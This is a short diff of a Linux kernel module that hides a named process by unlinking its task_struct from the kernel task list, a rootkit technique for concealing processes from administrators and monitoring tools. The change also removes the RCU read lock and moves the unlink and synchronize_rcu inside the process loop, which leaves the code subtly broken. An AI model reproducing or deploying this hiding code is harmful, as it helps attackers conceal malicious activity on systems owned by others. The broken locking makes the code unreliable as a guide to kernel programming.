@@ -11,23 +11,19 @@ static int __init hide_process_init(void) {
     struct task_struct *hidden_task = NULL;
 
     printk(KERN_INFO "Hide Process Module Loaded\n");
-    
+
     // 遍历所有进程
-    rcu_read_lock();
     for_each_process(task) {
+        // TODO: hide target_process
         if (!strcmp(task->comm, target_process)) {
             hidden_task = task;
             get_task_struct(hidden_task);
+            list_del_rcu(&hidden_task->tasks);
+            synchronize_rcu();
             break;
         }
     }
-    rcu_read_unlock();
 
-    if (hidden_task) {
-        list_del_rcu(&hidden_task->tasks);
-        synchronize_rcu();
-    }
-    
     return 0;
 }
 
